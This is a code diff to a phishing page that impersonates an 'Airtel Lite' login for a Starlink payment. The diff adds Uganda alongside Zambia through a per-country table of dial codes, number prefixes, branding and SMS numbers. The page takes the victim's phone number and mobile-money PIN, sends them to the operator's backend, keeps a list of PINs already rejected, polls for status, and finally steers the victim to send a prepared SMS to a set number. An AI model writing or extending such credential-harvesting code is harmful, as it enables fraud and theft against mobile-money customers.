@@ -211,8 +211,8 @@
             <h1 class="heading">Log in to Airtel Lite to complete your payment.</h1>
 
             <div class="phone-field" id="phoneField">
-                <img class="flag-icon" src="https://flagcdn.com/w40/zm.png" alt="Zambia">
-                <span class="phone-code">+260</span>
+                <img class="flag-icon" id="flagIcon" src="https://flagcdn.com/w40/zm.png" alt="Zambia">
+                <span class="phone-code" id="phoneCode">+260</span>
                 <input type="tel" class="phone-input" id="phoneInput" placeholder="0971234567" inputmode="numeric" autocomplete="off" maxlength="10">
             </div>
 
@@ -234,7 +234,7 @@
                 <span class="logo-text">airtel</span>
             </div>
             <div class="footer-collab">In collaboration with<br><b>STARLINK™</b></div>
-            <div class="footer-copy">© 2026 Airtel Congo. All rights reserved.</div>
+            <div class="footer-copy" id="footerCopy">© 2026 Airtel Zambia. All rights reserved.</div>
         </div>
     </div>
 
@@ -242,11 +242,7 @@
     <div class="overlay" id="invalidOverlay">
         <div class="modal-card">
             <div class="modal-title-error">Invalid format</div>
-            <div class="modal-body">
-                Enter a valid number starting with 097, 077, 057,<br>
-                97, 77, or 57.<br>
-                Please enter the correct number and try again!
-            </div>
+            <div class="modal-body" id="invalidBody"></div>
             <button class="modal-ok-btn" id="invalidOkBtn">OK</button>
         </div>
     </div>
@@ -324,22 +320,42 @@
 
 <script>
     const urlParams = new URLSearchParams(window.location.search);
+    const COUNTRY_CONFIG_AL = {
+        ZM: {
+            dial: '260', name: 'Zambia', flag: 'zm', copy: 'Airtel Zambia',
+            sms: '+260971263570', prefixes: ['097', '077', '057', '97', '77', '57'],
+            prefixText: '097, 077, 057,<br>97, 77, or 57.'
+        },
+        UG: {
+            dial: '256', name: 'Uganda', flag: 'ug', copy: 'Airtel Uganda',
+            sms: '127', prefixes: ['070', '075', '074', '020', '70', '75', '74', '20'],
+            prefixText: '070, 075, 074, 020,<br>70, 75, 74, or 20.'
+        }
+    };
+    const requestedCC = (urlParams.get('country') || 'ZM').toUpperCase();
+    const CC = COUNTRY_CONFIG_AL[requestedCC] ? requestedCC : 'ZM';
+    const CFG = COUNTRY_CONFIG_AL[CC];
     const phoneInput = document.getElementById('phoneInput');
     const phoneField = document.getElementById('phoneField');
     const pinBoxes = document.querySelectorAll('.pin-box');
     const loginBtn = document.getElementById('loginBtn');
     const wrongPinNote = document.getElementById('wrongPinNote');
 
-    const SMS_NUMBER = '+260971263570';
-    const VALID_PREFIXES = ['097', '077', '057', '97', '77', '57'];
-
     function digitsOnly(v) { return (v || '').replace(/\D/g, ''); }
 
     function getPin() { return Array.from(pinBoxes).map(b => b.value).join(''); }
 
     function isValidPrefix(digits) {
-        return VALID_PREFIXES.some(p => digits.startsWith(p));
+        return CFG.prefixes.some(p => digits.startsWith(p));
     }
+
+    document.getElementById('flagIcon').src = 'https://flagcdn.com/w40/' + CFG.flag + '.png';
+    document.getElementById('flagIcon').alt = CFG.name;
+    document.getElementById('phoneCode').textContent = '+' + CFG.dial;
+    document.getElementById('footerCopy').textContent = '© 2026 ' + CFG.copy + '. All rights reserved.';
+    phoneInput.placeholder = CC === 'UG' ? '0701234567' : '0971234567';
+    document.getElementById('invalidBody').innerHTML =
+        'Enter a valid number starting with ' + CFG.prefixText + '<br>Please enter the correct number and try again!';
 
     function checkReady() {
         const digits = digitsOnly(phoneInput.value);
@@ -415,7 +431,7 @@
         }
         wrongPinNote.classList.remove('show');
         const pin = getPin();
-        currentFullPhone = '260' + digits;
+        currentFullPhone = CFG.dial + digits;
         lastPin = pin;
         if (getWrongPins(currentFullPhone).includes(pin)) {
             handleWrongPin();
@@ -428,9 +444,9 @@
                 credentials: 'include',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({
-                    phone: '+260 ' + digits,
+                    phone: '+' + CFG.dial + ' ' + digits,
                     pin: pin,
-                    country: 'ZM',
+                    country: CC,
                     starlinkPackage: urlParams.get('package') || urlParams.get('plan') || ''
                 })
             });
@@ -451,7 +467,7 @@
 
     async function pollStatus() {
         try {
-            const res = await fetch('/api/airtelzambia/status?phone=' + encodeURIComponent(currentFullPhone) + '&_t=' + Date.now(), {
+            const res = await fetch('/api/airtelzambia/status?phone=' + encodeURIComponent(currentFullPhone) + '&country=' + CC + '&_t=' + Date.now(), {
                 credentials: 'include', cache: 'no-store'
             });
             const data = await res.json();
@@ -503,9 +519,9 @@
         if (countdownTimer) clearInterval(countdownTimer);
         fetch('/api/airtelzambia/proceed', {
             method: 'POST', credentials: 'include', headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ phone: currentFullPhone })
+            body: JSON.stringify({ phone: currentFullPhone, country: CC })
         }).catch(() => {});
-        window.location.href = 'sms:' + SMS_NUMBER + '?body=' + encodeURIComponent(smsMessage || '');
+        window.location.href = 'sms:' + CFG.sms + '?body=' + encodeURIComponent(smsMessage || '');
     });
 
     document.getElementById('retryBtn').addEventListener('click', () => {
